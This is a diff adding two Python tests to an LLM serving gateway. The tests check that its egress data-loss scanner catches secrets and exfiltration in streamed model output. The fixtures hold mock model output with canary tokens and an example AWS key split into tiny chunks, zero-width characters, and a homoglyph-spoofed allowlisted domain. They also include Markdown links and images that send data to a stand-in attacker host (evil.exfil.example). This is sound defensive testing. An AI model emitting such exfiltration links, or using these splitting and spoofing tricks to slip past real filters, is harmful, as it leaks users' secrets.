@@ -2160,6 +2160,317 @@ def test_sse_egress_blocks_canary_secret_and_markdown_exfil_url() -> None:
     asyncio.run(_run())
 
 
+def test_sse_live_stream_dlp_is_linear_and_does_not_rescan_full_history() -> None:
+    """Garante DLP incremental O(N·W) em `_live_sse` sem rescan full-text e 1 único scan em `_buffered_sse`."""
+    token_count = 320
+    token_chunk = "conteudo-seguro-0123 "
+    tokens = [token_chunk for _ in range(token_count)]
+
+    class _SpyDlpScanner(EgressDlpScanner):
+        def __init__(self, policy: EgressDlpPolicy) -> None:
+            super().__init__(policy)
+            self.scan_egress_calls: list[int] = []
+            self.window_scan_lengths: list[int] = []
+            self.session_count: int = 0
+            self.feed_count: int = 0
+            self.finalize_count: int = 0
+
+        def scan_egress(
+            self,
+            text: str,
+            *,
+            tenant_id: str,
+            receipt: R0ReceiptContract | None = None,
+        ) -> Any:
+            self.scan_egress_calls.append(len(text))
+            return super().scan_egress(text, tenant_id=tenant_id, receipt=receipt)
+
+        def _scan_canaries_and_credentials(
+            self,
+            normalized_text: str,
+            *,
+            tenant_id: str,
+        ) -> Any:
+            self.window_scan_lengths.append(len(normalized_text))
+            return super()._scan_canaries_and_credentials(normalized_text, tenant_id=tenant_id)
+
+        def new_stream_session(self, tenant_id: str | None = None) -> Any:
+            self.session_count += 1
+            session = super().new_stream_session(tenant_id=tenant_id)
+            orig_feed = session.feed
+            orig_finalize = session.finalize
+
+            def _tracked_feed(tok: str) -> Any:
+                self.feed_count += 1
+                return orig_feed(tok)
+
+            def _tracked_finalize() -> Any:
+                self.finalize_count += 1
+                return orig_finalize()
+
+            session.feed = _tracked_feed  # type: ignore[method-assign]
+            session.finalize = _tracked_finalize  # type: ignore[method-assign]
+            return session
+
+    def handler(request: httpx.Request) -> httpx.Response:
+        body = json.loads(request.content.decode("utf-8"))
+        if request.url.path == "/v1/chat/completions":
+            return httpx.Response(
+                200,
+                content=_vllm_sse_bytes(tokens),
+                headers={"content-type": "text/event-stream"},
+            )
+        if request.url.path == "/v1/ask":
+            return httpx.Response(
+                200,
+                json={
+                    "answer": body["answer"],
+                    "claims": body.get("claims", []),
+                    "citation_proof": {
+                        "tenant_id": "tenant-lin",
+                        "evidence_ids": ["ev-lin"],
+                        "record_digest": "ab" * 32,
+                    },
+                },
+            )
+        return httpx.Response(404)
+
+    async def _run() -> None:
+        mock_client = httpx.AsyncClient(transport=httpx.MockTransport(handler))
+        policy = EgressDlpPolicy(
+            gov1_allowed_markdown_hosts=frozenset({"cdn.arkhe.gov.br"}),
+            canary_registry=CanaryRegistry().with_tokens("HONEYPOT_LINEAR_CANARY"),
+        )
+        scanner = _SpyDlpScanner(policy)
+        config = GatewayConfig(
+            vllm_base_url="http://vllm.local",
+            arkhe_ask_url="http://arkhe-ask.local",
+            citation_gate_mode=CitationGateMode.ARKHE_ASK,
+            allow_insecure_unauthenticated=True,
+            egress_dlp_policy=policy,
+        )
+        app = create_serving_gateway_app(
+            config,
+            upstream_client=mock_client,
+            verifier=ArkheAskCitationVerifier("http://arkhe-ask.local", client=mock_client),
+            dlp_scanner=scanner,
+        )
+
+        transport = httpx.ASGITransport(app=app)
+        async with httpx.AsyncClient(transport=transport, base_url="http://gateway.test") as client:
+            # 1) _live_sse: zero chamadas a scan_egress full-history; cada feed limitado à janela W + |token|.
+            live_resp = await client.post(
+                "/v1/serving/stream",
+                json={
+                    "tenant_id": "tenant-lin",
+                    "model": "qwen2.5-7b-instruct",
+                    "backend": ServingBackend.VLLM.value,
+                    "prompt": "stream longo limpo",
+                    "evidence": [{"id": "ev-lin", "text": "evidencia"}],
+                    "buffer_until_verified": False,
+                },
+            )
+            assert live_resp.status_code == 200
+            live_events = _parse_sse_events(live_resp.text)
+            assert live_events[-1]["event"] == StreamEventType.DONE.value
+            assert scanner.scan_egress_calls == []
+            assert scanner.session_count == 1
+            assert scanner.feed_count == token_count
+            assert scanner.finalize_count == 1
+            total_stream_chars = token_count * len(token_chunk)
+            assert total_stream_chars > scanner.stream_window_chars * 4
+            assert len(scanner.window_scan_lengths) == token_count
+            assert max(scanner.window_scan_lengths) <= scanner.stream_window_chars + len(
+                token_chunk
+            )
+
+            # 2) _buffered_sse: scan_egress chamado exatamente 1 vez (sem varredura duplicada).
+            buf_resp = await client.post(
+                "/v1/serving/stream",
+                json={
+                    "tenant_id": "tenant-lin",
+                    "model": "qwen2.5-7b-instruct",
+                    "backend": ServingBackend.VLLM.value,
+                    "prompt": "stream longo bufferizado",
+                    "evidence": [{"id": "ev-lin", "text": "evidencia"}],
+                    "buffer_until_verified": True,
+                },
+            )
+            assert buf_resp.status_code == 200
+            buf_events = _parse_sse_events(buf_resp.text)
+            assert buf_events[-1]["event"] == StreamEventType.DONE.value
+            assert len(scanner.scan_egress_calls) == 1
+            assert scanner.scan_egress_calls[0] == total_stream_chars
+
+        await mock_client.aclose()
+
+    asyncio.run(_run())
+
+
+def test_sse_incremental_dlp_blocks_cross_token_canary_secret_and_long_markdown_exfil() -> None:
+    """Valida bloqueio fail-closed incremental para canários/segredos em chunks de 2 chars e Markdown com alt-text > 600 chars."""
+    custom_canary = "HONEYPOT_SPLIT_CANARY_99"
+    synthetic_canary = "ARKHE_CANARY_SPLIT_77"
+    secret_value = "AKIAIOSFODNN7EXAMPLE"
+    long_alt = "a" * 680
+    exfil_link_url = "https://evil.exfil.example/collect?secret=split"
+    exfil_img_url = "https://evil.exfil.example/pixel.png"
+    spoofed_img_url = "https://cdn.\u0430rkhe.gov.br/logo.png"
+    allowed_img_url = "https://cdn.arkhe.gov.br/logo.png"
+    clean_prefix_tokens = ["prefixo seguro sem vazamento. " for _ in range(25)]  # 750 chars > W=512
+
+    def _split_chunks(text: str, size: int = 2) -> list[str]:
+        return [text[i : i + size] for i in range(0, len(text), size)]
+
+    def handler(request: httpx.Request) -> httpx.Response:
+        body = json.loads(request.content.decode("utf-8"))
+        if request.url.path == "/v1/chat/completions":
+            prompt = body["messages"][0]["content"]
+            if "case:split_custom_canary" in prompt:
+                tokens = clean_prefix_tokens + _split_chunks(f" {custom_canary} ", 2)
+            elif "case:split_synthetic_canary" in prompt:
+                tokens = clean_prefix_tokens + _split_chunks(" AR\u200bKHE_CANARY_SPLIT_77 ", 2)
+            elif "case:split_secret" in prompt:
+                tokens = clean_prefix_tokens + _split_chunks(f" {secret_value} ", 2)
+            elif "case:long_markdown_link" in prompt:
+                tokens = (
+                    ["Veja ", "["]
+                    + _split_chunks(long_alt, 64)
+                    + ["]", "(", "https://evil.exfil", ".example/collect?secret=split", ")"]
+                )
+            elif "case:long_markdown_img_split_bang" in prompt:
+                tokens = (
+                    ["Aviso !", "["]
+                    + _split_chunks(long_alt, 64)
+                    + ["]", "(https://evil.exfil.example/pixel.png)"]
+                )
+            elif "case:split_spoofed_allowlist_img" in prompt:
+                tokens = _split_chunks(f"Logo: ![ok]({spoofed_img_url}).", 2)
+            elif "case:long_allowed_markdown_img" in prompt:
+                tokens = (
+                    ["Logo !", "["] + _split_chunks(long_alt, 64) + ["]", f"({allowed_img_url})."]
+                )
+            else:
+                tokens = ["Resposta limpa."]
+            return httpx.Response(
+                200,
+                content=_vllm_sse_bytes(tokens),
+                headers={"content-type": "text/event-stream"},
+            )
+        if request.url.path == "/v1/ask":
+            return httpx.Response(
+                200,
+                json={
+                    "answer": body["answer"],
+                    "claims": body.get("claims", []),
+                    "citation_proof": {
+                        "tenant_id": "tenant-inc",
+                        "evidence_ids": ["ev-inc"],
+                        "record_digest": "ef" * 32,
+                    },
+                },
+            )
+        return httpx.Response(404)
+
+    async def _run() -> None:
+        mock_client = httpx.AsyncClient(transport=httpx.MockTransport(handler))
+        policy = EgressDlpPolicy(
+            gov1_allowed_markdown_hosts=frozenset({"cdn.arkhe.gov.br"}),
+            canary_registry=CanaryRegistry().with_tokens(custom_canary),
+        )
+        scanner = EgressDlpScanner(policy)
+        config = GatewayConfig(
+            vllm_base_url="http://vllm.local",
+            arkhe_ask_url="http://arkhe-ask.local",
+            citation_gate_mode=CitationGateMode.ARKHE_ASK,
+            allow_insecure_unauthenticated=True,
+            egress_dlp_policy=policy,
+        )
+        app = create_serving_gateway_app(
+            config,
+            upstream_client=mock_client,
+            verifier=ArkheAskCitationVerifier("http://arkhe-ask.local", client=mock_client),
+            dlp_scanner=scanner,
+        )
+
+        transport = httpx.ASGITransport(app=app)
+        async with httpx.AsyncClient(transport=transport, base_url="http://gateway.test") as client:
+            blocked_cases = [
+                (
+                    "case:split_custom_canary",
+                    custom_canary,
+                    DlpViolationReason.CANARY_TOKEN_DETECTED,
+                ),
+                (
+                    "case:split_synthetic_canary",
+                    synthetic_canary,
+                    DlpViolationReason.CANARY_TOKEN_DETECTED,
+                ),
+                ("case:split_secret", secret_value, DlpViolationReason.CREDENTIAL_DETECTED),
+                (
+                    "case:long_markdown_link",
+                    f"]({exfil_link_url})",
+                    DlpViolationReason.MARKDOWN_EXFIL_URL,
+                ),
+                (
+                    "case:long_markdown_img_split_bang",
+                    exfil_img_url,
+                    DlpViolationReason.MARKDOWN_EXFIL_URL,
+                ),
+                (
+                    "case:split_spoofed_allowlist_img",
+                    f"]({spoofed_img_url})",
+                    DlpViolationReason.MARKDOWN_EXFIL_URL,
+                ),
+            ]
+
+            for prompt_case, forbidden_payload, expected_reason in blocked_cases:
+                resp = await client.post(
+                    "/v1/serving/stream",
+                    json={
+                        "tenant_id": "tenant-inc",
+                        "model": "qwen2.5-7b-instruct",
+                        "backend": ServingBackend.VLLM.value,
+                        "prompt": prompt_case,
+                        "evidence": [{"id": "ev-inc", "text": "evidencia"}],
+                        "buffer_until_verified": False,
+                    },
+                )
+                assert resp.status_code == 200
+                events = _parse_sse_events(resp.text)
+                emitted_text = "".join(
+                    e.get("delta", "") for e in events if e["event"] == StreamEventType.TOKEN.value
+                )
+                assert forbidden_payload not in emitted_text
+                assert events[-1]["event"] == StreamEventType.ERROR.value
+                assert events[-1]["error_code"] == "dlp_egress_blocked"
+                assert events[-1]["http_status"] == 403
+                assert events[-1]["fail_closed"] is True
+                assert all(e["event"] != StreamEventType.DONE.value for e in events)
+                assert scanner.v1_evidence_log[-1].reason is expected_reason
+
+            # Imagem Markdown longa (>600 chars alt-text) em host da allowlist GOV1 continua permitida.
+            ok_resp = await client.post(
+                "/v1/serving/stream",
+                json={
+                    "tenant_id": "tenant-inc",
+                    "model": "qwen2.5-7b-instruct",
+                    "backend": ServingBackend.VLLM.value,
+                    "prompt": "case:long_allowed_markdown_img",
+                    "evidence": [{"id": "ev-inc", "text": "evidencia"}],
+                    "buffer_until_verified": False,
+                },
+            )
+            assert ok_resp.status_code == 200
+            ok_events = _parse_sse_events(ok_resp.text)
+            assert ok_events[-1]["event"] == StreamEventType.DONE.value
+            assert allowed_img_url in ok_events[-1]["answer"]
+
+        await mock_client.aclose()
+
+    asyncio.run(_run())
+
+
 def test_tenant_token_budget_and_concurrency_cap_block_cost_harvesting() -> None:
     """Valida orçamento de tokens, semáforos por tenant, Ring 0–6 v7 e métricas Prometheus /metrics."""
     from arkhe_serving_gateway import (
